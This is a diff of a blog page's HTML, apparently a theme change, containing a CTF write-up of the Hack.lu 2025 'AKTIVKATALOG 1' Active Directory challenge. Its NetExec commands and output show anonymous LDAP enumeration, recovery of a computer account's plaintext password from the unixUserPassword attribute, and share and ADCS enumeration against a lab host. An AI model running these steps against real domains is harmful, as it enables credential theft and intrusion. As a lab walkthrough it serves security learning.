@@ -1,12 +1,12 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>AKTIVKATALOG 1 - Hack.lu CTF 2025 · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/AKTIVKATALOG-1-Hack-lu-CTF-2025/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
@@ -40,27 +40,22 @@
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -69,45 +64,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -115,10 +90,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -133,79 +106,336 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 304">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#2f5bd3;--cat-d:#8aa8ff" href="/categories/writeups/">writeups</a>
-        </nav>
-      
-      <h1 class="post-title">AKTIVKATALOG 1 - Hack.lu CTF 2025</h1>
-      
-      
+    <h1>AKTIVKATALOG 1 - Hack.lu CTF 2025</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/writeups/">Writeups</a></li>
   <li><time datetime="2025-10-20T14:01:50.000Z">Oct 20, 2025</time></li>
-  <li class="meta-updated">Updated <time datetime="2026-11-15T14:21:16.000Z">Nov 15, 2026</time></li>
+  <li>Updated <time datetime="2026-11-15T14:21:16.000Z">Nov 15, 2026</time></li>
   <li>2 min read</li>
-  <li class="meta-words">386 words</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>AKTIVKATALOG 1 is an Active Directory challenge from Hack.lu CTF 2025, created by NeffIsBack and Steffen. It involves enumerating the unixUserPassword attribute and ADCS</p>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <p>AKTIVKATALOG 1 is an Active Directory challenge from Hack.lu CTF 2025, created by NeffIsBack and Steffen. It involves enumerating the unixUserPassword attribute and ADCS</p>
 <h4 id="Note"><a href="#Note" class="headerlink" title="Note"></a>Note</h4><p>My NetExec version is the latest, I installed it using:</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>git <span class="built_in">clone</span> https://github.com/Pennyw0rth/NetExec</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span><span class="built_in">cd</span> NetExec</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>NetExec git:(main) ✗ python3 -m pipx install . --force</span><br><span class="line is-out">Installing to existing venv <span class="string">&#x27;netexec&#x27;</span></span><br><span class="line is-out">  installed package netexec 1.4.0+1009.3d407b47, installed using Python 3.12.3</span><br><span class="line is-out">  These apps are now globally available</span><br><span class="line is-out">    - NetExec</span><br><span class="line is-out">    - netexec</span><br><span class="line is-out">    - nxc</span><br><span class="line is-out">    - nxcdb</span><br><span class="line is-out"><span class="keyword">done</span>! ✨ 🌟 ✨</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">➜  </span>NetExec git:(main) ✗ nxc --version</span><br><span class="line is-out">1.4.0 - SmoothOperator - 3d407b47 - 1009</span><br></pre></td></tr></table></div></figure>
-<p>My Certipy version is:</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy --version</span><br><span class="line is-out">Certipy v5.0.3 - by Oliver Lyak (ly4k)</span><br></pre></td></tr></table></div></figure>
-<h2 id="Enumeration"><a href="#Enumeration" class="headerlink" title="Enumeration"></a>Enumeration</h2><p>I’ll use netexec to generate the hosts file line and add it to <code class="nb">/etc/hosts</code></p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb 10.244.0.10 --generate-hosts-file hosts</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domin:hack.lu) (signing:True) (SMBv1:False) (Null Auth:True)</span><br><span class="line is-cmd"><span class="m-prompt">➜  </span><span class="built_in">cat</span> hosts</span><br><span class="line is-out">10.244.0.10     DC01.hack.lu hack.lu DC01</span><br></pre></td></tr></table></div></figure>
-<p>Running netexec with the <code class="nb">--users</code> and <code class="nb">--shares</code> flags doesn’t show anything suspicious. However, we can use the <code class="nb">--computers</code> flag to enumerate domain computers</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc ldap 10.244.0.10 -u <span class="string">&#x27;&#x27;</span> -p <span class="string">&#x27;&#x27;</span> --computers</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [+] hack.lu\:</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [*] Total records returned: 2</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             DC01$</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             dator$</span><br></pre></td></tr></table></div></figure>
-<p>As you can see, we have the <code class="nb">DC01$</code> account and another computer account called <code class="nb">dator$</code>. There’s an LDAP attribute called <code class="nb">unixUserPassword</code> that is sometimes populated with plaintext credentials. To enumerate it, we can use the <code>get-unixUserPassword</code> module from netexec, which in this case returns the computer account’s password</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc ldap 10.244.0.10 -u <span class="string">&#x27;&#x27;</span> -p <span class="string">&#x27;&#x27;</span> -M get-unixUserPassword</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [+] hack.lu\:</span><br><span class="line is-out">GET-UNIX... 10.244.0.10     389    DC01             [+] Found following <span class="built_in">users</span>:</span><br><span class="line is-out">GET-UNIX... 10.244.0.10     389    DC01             User: dator$ unixUserPassword: vy6A8VGpN7gMxZ</span><br></pre></td></tr></table></div></figure>
-<p>Now that we have credentials, we can do further enumeration like listing users and shares but nothing is interesting was found</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb 10.244.0.10 -u <span class="string">&#x27;dator$&#x27;</span> -p <span class="string">&#x27;vy6A8VGpN7gMxZ&#x27;</span> --<span class="built_in">users</span></span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domin:hack.lu) (signing:True) (SMBv1:False) (Null Auth:True)</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             -Username-                    -Last PW Set-       -BadPW- -Description-</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             Administratör                 2025-10-08 13:28:59 0       Fördefinierat administratörskonto för datorn/domänen</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             Gäst                          &lt;never&gt;             0       Fördefinierat gästkonto för datorn/domänen</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             krbtgt                        2025-10-08 14:10:03 0       Tjänstkonto för KDC (Key Distribution Center)</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Enumerated 3 <span class="built_in">local</span> <span class="built_in">users</span>: HACK</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>git clone https://github.com/Pennyw0rth/NetExec</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>cd NetExec</span>
+<span class="is-cmd"><span class="m-prompt">$ </span>python3 -m pipx install . --force</span>
+Installing to existing venv &#x27;netexec&#x27;
+  installed package netexec 1.4.0+1009.3d407b47, installed using Python 3.12.3
+  These apps are now globally available
+    - NetExec
+    - netexec
+    - nxc
+    - nxcdb
+done! ✨ 🌟 ✨
 
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb 10.244.0.10 -u <span class="string">&#x27;dator$&#x27;</span> -p <span class="string">&#x27;vy6A8VGpN7gMxZ&#x27;</span> --shares</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domin:hack.lu) (signing:True) (SMBv1:False) (Null Auth:True)</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             [*] Enumerated shares</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             Share           Permissions     Remark</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             -----           -----------     ------</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             ADMIN$                          Fjärradmin</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             C$                              Standardresurs</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             IPC$            READ            Fjärr-IPC</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             NETLOGON        READ            Resurs för serverinloggning</span><br><span class="line is-out">SMB         10.244.0.10     445    DC01             SYSVOL          READ            Resurs för serverinloggning</span><br></pre></td></tr></table></div></figure>
+<span class="is-cmd"><span class="m-prompt">$ </span>nxc --version</span>
+1.4.0 - SmoothOperator - 3d407b47 - 1009</pre></div></figure>
+<p>My Certipy version is:</p>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy --version</span>
+Certipy v5.0.3 - by Oliver Lyak (ly4k)</pre></div></figure>
+<h2 id="Enumeration"><a href="#Enumeration" class="headerlink" title="Enumeration"></a>Enumeration</h2><p>I’ll use netexec to generate the hosts file line and add it to <code class="nb">/etc/hosts</code></p>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.244.0.10 --generate-hosts-file hosts</span>
+SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domin:hack.lu) (signing:True) (SMBv1:False) (Null Auth:True)
+<span class="is-cmd"><span class="m-prompt">$ </span>cat hosts</span>
+10.244.0.10     DC01.hack.lu hack.lu DC01</pre></div></figure>
+<p>Running netexec with the <code class="nb">--users</code> and <code class="nb">--shares</code> flags doesn’t show anything suspicious. However, we can use the <code class="nb">--computers</code> flag to enumerate domain computers</p>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc ldap 10.244.0.10 -u &#x27;&#x27; -p &#x27;&#x27; --computers</span>
+LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)
+LDAP        10.244.0.10     389    DC01             [+] hack.lu\:
+LDAP        10.244.0.10     389    DC01             [*] Total records returned: 2
+LDAP        10.244.0.10     389    DC01             DC01$
+LDAP        10.244.0.10     389    DC01             dator$</pre></div></figure>
+<p>As you can see, we have the <code class="nb">DC01$</code> account and another computer account called <code class="nb">dator$</code>. There’s an LDAP attribute called <code class="nb">unixUserPassword</code> that is sometimes populated with plaintext credentials. To enumerate it, we can use the <code>get-unixUserPassword</code> module from netexec, which in this case returns the computer account’s password</p>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc ldap 10.244.0.10 -u &#x27;&#x27; -p &#x27;&#x27; -M get-unixUserPassword</span>
+LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)
+LDAP        10.244.0.10     389    DC01             [+] hack.lu\:
+GET-UNIX... 10.244.0.10     389    DC01             [+] Found following users:
+GET-UNIX... 10.244.0.10     389    DC01             User: dator$ unixUserPassword: vy6A8VGpN7gMxZ</pre></div></figure>
+<p>Now that we have credentials, we can do further enumeration like listing users and shares but nothing is interesting was found</p>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.244.0.10 -u &#x27;dator$&#x27; -p &#x27;vy6A8VGpN7gMxZ&#x27; --users</span>
+SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domin:hack.lu) (signing:True) (SMBv1:False) (Null Auth:True)
+SMB         10.244.0.10     445    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ
+SMB         10.244.0.10     445    DC01             -Username-                    -Last PW Set-       -BadPW- -Description-
+SMB         10.244.0.10     445    DC01             Administratör                 2025-10-08 13:28:59 0       Fördefinierat administratörskonto för datorn/domänen
+SMB         10.244.0.10     445    DC01             Gäst                          &lt;never&gt;             0       Fördefinierat gästkonto för datorn/domänen
+SMB         10.244.0.10     445    DC01             krbtgt                        2025-10-08 14:10:03 0       Tjänstkonto för KDC (Key Distribution Center)
+SMB         10.244.0.10     445    DC01             [*] Enumerated 3 local users: HACK</pre></div></figure>
+
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb 10.244.0.10 -u &#x27;dator$&#x27; -p &#x27;vy6A8VGpN7gMxZ&#x27; --shares</span>
+SMB         10.244.0.10     445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domin:hack.lu) (signing:True) (SMBv1:False) (Null Auth:True)
+SMB         10.244.0.10     445    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ
+SMB         10.244.0.10     445    DC01             [*] Enumerated shares
+SMB         10.244.0.10     445    DC01             Share           Permissions     Remark
+SMB         10.244.0.10     445    DC01             -----           -----------     ------
+SMB         10.244.0.10     445    DC01             ADMIN$                          Fjärradmin
+SMB         10.244.0.10     445    DC01             C$                              Standardresurs
+SMB         10.244.0.10     445    DC01             IPC$            READ            Fjärr-IPC
+SMB         10.244.0.10     445    DC01             NETLOGON        READ            Resurs för serverinloggning
+SMB         10.244.0.10     445    DC01             SYSVOL          READ            Resurs för serverinloggning</pre></div></figure>
 <h2 id="ADCS"><a href="#ADCS" class="headerlink" title="ADCS"></a>ADCS</h2><p>One important thing to check in an Active Directory environment is ADCS (Active Directory Certificate Services). Let’s use the <code class="nb">adcs</code> module from netexec to see if it’s in use</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc ldap 10.244.0.10 -u <span class="string">&#x27;dator$&#x27;</span> -p <span class="string">&#x27;vy6A8VGpN7gMxZ&#x27;</span> -M adcs</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ</span><br><span class="line is-out">ADCS        10.244.0.10     389    DC01             [*] Starting LDAP search with search filter <span class="string">&#x27;(objectClass=pKIEnrollmentService)&#x27;</span></span><br><span class="line is-out">ADCS        10.244.0.10     389    DC01             Found PKI Enrollment Server: DC01.hack.lu</span><br><span class="line is-out">ADCS        10.244.0.10     389    DC01             Found CN: hack-DC01-CA</span><br><span class="line is-out">ADCS        10.244.0.10     389    DC01             Found PKI Enrollment WebService: https://dc01.hack.lu/hack-DC01-CA_CES_Kerberos/service.svc/CES</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight bash is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc ldap 10.244.0.10 -u &#x27;dator$&#x27; -p &#x27;vy6A8VGpN7gMxZ&#x27; -M adcs</span>
+LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)
+LDAP        10.244.0.10     389    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ
+ADCS        10.244.0.10     389    DC01             [*] Starting LDAP search with search filter &#x27;(objectClass=pKIEnrollmentService)&#x27;
+ADCS        10.244.0.10     389    DC01             Found PKI Enrollment Server: DC01.hack.lu
+ADCS        10.244.0.10     389    DC01             Found CN: hack-DC01-CA
+ADCS        10.244.0.10     389    DC01             Found PKI Enrollment WebService: https://dc01.hack.lu/hack-DC01-CA_CES_Kerberos/service.svc/CES</pre></div></figure>
 <p>Indeed, ADCS is present here. The next step is to look for vulnerable templates using tools like Certipy. Netexec recently added a new module called <code class="nb">certipy-find</code> that works like the certipy find command to look for vulnerable templates</p>
